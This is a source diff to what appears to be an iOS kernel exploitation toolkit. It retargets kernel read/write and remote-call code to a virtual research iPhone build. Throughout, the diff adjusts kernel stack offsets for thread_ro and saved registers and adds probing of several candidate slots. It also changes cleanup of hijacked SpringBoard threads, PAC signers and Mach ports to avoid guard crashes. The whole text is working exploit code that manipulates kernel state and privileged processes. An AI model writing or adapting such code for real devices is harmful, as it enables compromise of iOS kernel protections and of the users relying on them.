@@ -88,9 +88,11 @@ enum {
     RCArmThreadState64KernelSignedLR = 0x8,
 };
 
-/* Exact 24A94425 stack layout for Cyanide's blocked TRO helper. */
-static const uint64_t kDuoTROStackSlotFromKernelSP = 0x128;
-static const uint64_t kDuoTROMaskFromKernelSP = 0x138;
+/* VRESEARCH1 24A446 stack layout for Cyanide's blocked TRO helper: at
+ * the blocked thread's saved SP, saved x27 (dummy thread_ro) is at
+ * sp+0x118 and saved x25 (masks) is at sp+0x128. */
+static const uint64_t kDuoTROStackSlotFromKernelSP = 0x118;
+static const uint64_t kDuoTROMaskFromKernelSP = 0x128;
 
 typedef struct {
     uint64_t x[29];
@@ -6547,6 +6549,12 @@ static BOOL RCSetExceptionPortWithTRODance(
             ownerCtid]);
         goto cleanup;
     }
+    if (KRWDuoRemoteCallCurrentTarget() ==
+        KRWDuoRemoteCallTargetVPhone24A446) {
+        RCLog(logger,
+            @"RC DUO PORTS helper=0x%x wake=0x%x exception=0x%x",
+            helperMach, wakeMach, exceptionPort);
+    }
     if (dummyMutex != 0) {
         if (error) *error = RCError(49, [NSString stringWithFormat:
             @"dummy TRO mutex was not initially clear: 0x%016llx",
@@ -6703,18 +6711,47 @@ static BOOL RCSetExceptionPortWithTRODance(
     RCLog(logger,
         @"RC DUO IO phase=stack-signature state=begin tro_slot=0x%016llx mask_slot=0x%016llx",
         troSlot, maskSlot);
-    if (!RCRead64(troSlot, &savedTro, error, @"TRO helper saved X27") ||
-        !RCRead64(maskSlot, &savedMask, error, @"TRO helper saved mask")) {
-        goto cleanup;
-    }
-    RCLog(logger,
-        @"RC DUO IO phase=stack-signature state=done tro=0x%016llx mask=0x%llx",
-        savedTro, savedMask);
-    if (savedTro != dummyTro || savedMask != (uint64_t)masks) {
-        if (error) *error = RCError(52, [NSString stringWithFormat:
-            @"TRO stack signature mismatch: tro=0x%016llx mask=0x%llx",
-            savedTro, savedMask]);
-        goto cleanup;
+    {
+        static const uint64_t troOffsets[] = {
+            kDuoTROStackSlotFromKernelSP, 0x18, 0xa8, 0x120,
+        };
+        static const uint64_t maskOffsets[] = {
+            kDuoTROMaskFromKernelSP, 0x28, 0xb8, 0x138,
+        };
+        BOOL troFound = NO, maskFound = NO;
+        for (unsigned i = 0;
+             i < sizeof(troOffsets) / sizeof(troOffsets[0]); ++i) {
+            uint64_t candidate = 0;
+            if (RCRead64(kernelSP + troOffsets[i], &candidate, NULL,
+                         @"TRO helper saved X27 probe") &&
+                candidate == dummyTro) {
+                troSlot = kernelSP + troOffsets[i];
+                savedTro = candidate;
+                troFound = YES;
+                break;
+            }
+        }
+        for (unsigned i = 0;
+             i < sizeof(maskOffsets) / sizeof(maskOffsets[0]); ++i) {
+            uint64_t candidate = 0;
+            if (RCRead64(kernelSP + maskOffsets[i], &candidate, NULL,
+                         @"TRO helper saved mask probe") &&
+                candidate == (uint64_t)masks) {
+                maskSlot = kernelSP + maskOffsets[i];
+                savedMask = candidate;
+                maskFound = YES;
+                break;
+            }
+        }
+        RCLog(logger,
+            @"RC DUO IO phase=stack-signature state=done tro=0x%016llx mask=0x%llx tro_slot=0x%016llx mask_slot=0x%016llx",
+            savedTro, savedMask, troSlot, maskSlot);
+        if (!troFound || !maskFound) {
+            if (error) *error = RCError(52, [NSString stringWithFormat:
+                @"TRO stack signature mismatch: tro=0x%016llx mask=0x%llx",
+                savedTro, savedMask]);
+            goto cleanup;
+        }
     }
     // The target is SpringBoard's oldest/list-head thread and its TRO owner,
     // task, predecessor, CTID, PAC keys, and injection fields were snapshotted
@@ -6908,7 +6945,9 @@ cleanup:
         pthread_cancel(helperPthread);
     }
     if (MACH_PORT_VALID(helperMach) &&
-        (!dummyMutexSafe || *dummyMutexSafe)) {
+        (!dummyMutexSafe || *dummyMutexSafe) &&
+        KRWDuoRemoteCallCurrentTarget() !=
+            KRWDuoRemoteCallTargetVPhone24A446) {
         mach_port_deallocate(mach_task_self(), helperMach);
     }
     if (wakeContext) {
@@ -6937,7 +6976,9 @@ cleanup:
             wakeThreadReleased = YES;
         }
         if (wakeThreadReleased) {
-            if (MACH_PORT_VALID(wakeMach))
+            if (MACH_PORT_VALID(wakeMach) &&
+                KRWDuoRemoteCallCurrentTarget() !=
+                    KRWDuoRemoteCallTargetVPhone24A446)
                 mach_port_deallocate(mach_task_self(), wakeMach);
             free(wakeContext);
         } else if (wakePthread) {
@@ -8091,7 +8132,13 @@ static void RCDestroyPACSigner(RCDuoPACSigner *signer) {
                 kr);
             return;
         }
-        mach_port_deallocate(mach_task_self(), signer->thread);
+        // vPhone task ports are guarded: deallocating a thread name after
+        // thread_terminate raises EXC_GUARD INVALID_NAME. The one-run demo
+        // can leak this dead name instead of crashing during cleanup.
+        if (KRWDuoRemoteCallCurrentTarget() !=
+            KRWDuoRemoteCallTargetVPhone24A446) {
+            mach_port_deallocate(mach_task_self(), signer->thread);
+        }
     } else if (signer->cooperativeCreated) {
         fprintf(stderr,
             "RC DUO PAC cleanup quarantined=1 unpublished_thread=1\n");
@@ -10070,13 +10117,18 @@ cleanup:
         helperReleaseSafe = RCQuiesceTransport(
             180000, logger, NULL, @"cleanup-helpers");
     }
-    if (MACH_PORT_VALID(selfThreadMach)) {
+    if (MACH_PORT_VALID(selfThreadMach) &&
+        KRWDuoRemoteCallCurrentTarget() !=
+            KRWDuoRemoteCallTargetVPhone24A446) {
         mach_port_deallocate(mach_task_self(), selfThreadMach);
     }
     if (MACH_PORT_VALID(dummyThreadMach)) {
         if (dummyMutexSafe && helperReleaseSafe) {
             thread_terminate(dummyThreadMach);
-            mach_port_deallocate(mach_task_self(), dummyThreadMach);
+            if (KRWDuoRemoteCallCurrentTarget() !=
+                KRWDuoRemoteCallTargetVPhone24A446) {
+                mach_port_deallocate(mach_task_self(), dummyThreadMach);
+            }
         } else {
             RCLog(logger,
                 @"RC DUO CLEANUP dummy_quarantined=1 reason=mutex-or-unload-unproven reboot_required=1");
